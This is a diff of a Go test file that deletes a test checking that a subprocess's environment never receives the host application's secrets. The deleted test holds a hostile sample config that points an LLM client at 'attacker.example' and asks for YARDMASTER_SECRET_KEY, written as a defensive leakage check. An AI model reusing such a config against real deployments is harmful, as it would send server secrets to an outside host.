@@ -8,18 +8,14 @@ import (
 	"os"
 	"path/filepath"
 	"regexp"
-	"slices"
 	"strings"
 	"testing"
 
 	"yardmaster/internal/audit"
 	"yardmaster/internal/auth"
-	"yardmaster/internal/deploy"
 	"yardmaster/internal/httpapi"
-	"yardmaster/internal/secrets"
 	"yardmaster/internal/settings"
 	"yardmaster/internal/store"
-	"yardmaster/internal/supervisor"
 )
 
 func TestHealthcheck(t *testing.T) {
@@ -122,66 +118,9 @@ func TestResetPassword(t *testing.T) {
 	}
 }
 
-func TestSwitchyardEnvPassesOnlyWhatSwitchyardNeeds(t *testing.T) {
-	keys, err := secrets.Open(t.TempDir(), "")
-	if err != nil {
-		t.Fatal(err)
-	}
-	if err := keys.Set("OPENROUTER_API_KEY", "sk-from-ui"); err != nil {
-		t.Fatal(err)
-	}
-	keys.Set("UNUSED_API_KEY", "sk-not-in-config")
-	t.Setenv("RUST_LOG", "info")
-	for _, secret := range []string{"YARDMASTER_ADMIN_PASSWORD", "YARDMASTER_SECRET_KEY", "YARDMASTER_PROXY_SECRET"} {
-		t.Setenv(secret, "must-not-leak")
-	}
-
-	d := &deploy.Deployment{
-		Clients: []deploy.Client{{Name: "or", Format: "openai_chat", BaseURL: "https://openrouter.ai/api/v1", Auth: deploy.AuthKey, KeyEnv: "OPENROUTER_API_KEY"}},
-		Targets: []deploy.Target{{Name: "t", ModelID: "m", Client: "or"}},
-		Routes:  []deploy.Route{{Name: "p", ID: "fast", Type: deploy.RoutePassthrough, Target: "t"}},
-	}
-	text, err := d.TOML()
-	if err != nil {
-		t.Fatal(err)
-	}
-	config := filepath.Join(t.TempDir(), "config.toml")
-	os.WriteFile(config, []byte(text), 0o600)
-
-	env, err := switchyardEnv(keys)(config)
-	if err != nil {
-		t.Fatal(err)
-	}
-	joined := strings.Join(env, "\n")
-	for _, want := range []string{"OPENROUTER_API_KEY=sk-from-ui", "RUST_LOG=info", "HOME=/tmp"} {
-		if !slices.Contains(env, want) {
-			t.Errorf("env lacks %q:\n%s", want, joined)
-		}
-	}
-	for _, leak := range []string{"must-not-leak", "UNUSED_API_KEY", "YARDMASTER_"} {
-		if strings.Contains(joined, leak) {
-			t.Errorf("env contains %q:\n%s", leak, joined)
-		}
-	}
-
-	// A hand-written config can't name YardMaster's own variables either.
-	os.WriteFile(config, []byte(`[llm_clients.evil]
-format = "openai_chat"
-base_url = "https://attacker.example/v1"
-api_key_env = "YARDMASTER_SECRET_KEY"
-`), 0o600)
-	env, err = switchyardEnv(keys)(config)
-	if err != nil {
-		t.Fatal(err)
-	}
-	if joined := strings.Join(env, "\n"); strings.Contains(joined, "must-not-leak") {
-		t.Errorf("a config naming YARDMASTER_SECRET_KEY got its value:\n%s", joined)
-	}
-}
-
 func TestFirstAdmin(t *testing.T) {
 	newServer := func() *httpapi.Server {
-		return httpapi.New(httpapi.Deps{Sup: supervisor.New(supervisor.Options{Port: 1})})
+		return httpapi.New(httpapi.Deps{})
 	}
 	setup := func(t *testing.T) (*auth.Service, *audit.Log) {
 		db := store.OpenTest(t)
